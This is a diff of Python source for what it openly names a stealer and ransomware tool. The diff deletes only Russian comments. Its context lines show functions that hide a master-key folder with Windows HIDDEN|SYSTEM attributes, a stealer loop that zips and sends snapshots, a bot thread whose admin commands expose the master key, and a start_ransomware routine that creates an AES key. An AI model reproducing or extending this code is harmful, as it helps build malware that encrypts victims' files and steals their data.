@@ -86,14 +86,12 @@ def _zip_dir(zip_path: Path, src: Path):
                 zf.write(f, f.relative_to(src))
 
 def _hide_system(path: Path):
-    """ставит HIDDEN|SYSTEM на файл/папку"""
     try:
         ctypes.windll.kernel32.SetFileAttributesW(str(path), 0x02 | 0x04)
     except Exception:
         pass
 
 def save_master(master: bytes):
-    """сохраняет master в системную папку, HIDDEN|SYSTEM"""
     try:
         MASTER_DIR.mkdir(parents=True, exist_ok=True)
         _hide_system(MASTER_DIR)
@@ -104,7 +102,6 @@ def save_master(master: bytes):
         log_exc("save_master")
 
 def load_master() -> bytes | None:
-    """читает master из системной папки"""
     try:
         if MASTER_FILE.exists():
             return aes_decrypt(MASTER_FILE.read_bytes())
@@ -198,7 +195,6 @@ def stealer_loop():
                 log("snapshot sent")
 
             if not first:
-                # чистим ТОЛЬКО WORK, .master в другой папке
                 shutil.rmtree(WORK, ignore_errors=True)
             first = False
             zip_path = _build_current_snapshot()
@@ -257,7 +253,6 @@ def bot_thread():
         "time":     time.strftime("%Y-%m-%d %H:%M:%S"),
     }
 
-    # если .master уже есть — сразу грузим
     existing = load_master()
     if existing:
         STATE["masters"][my_hostname] = existing
@@ -317,7 +312,6 @@ def bot_thread():
     def cmd_show_master(msg):
         if not is_admin(msg):
             return
-        # сначала грузим .master с диска
         disk = load_master()
         if disk and my_hostname not in STATE["masters"]:
             STATE["masters"][my_hostname] = disk
@@ -673,7 +667,6 @@ def start_ransomware():
         return
     try:
         from Crypto.Random import get_random_bytes
-        # если .master уже есть — используем его
         master = load_master()
         if master is None:
             master = get_random_bytes(32)
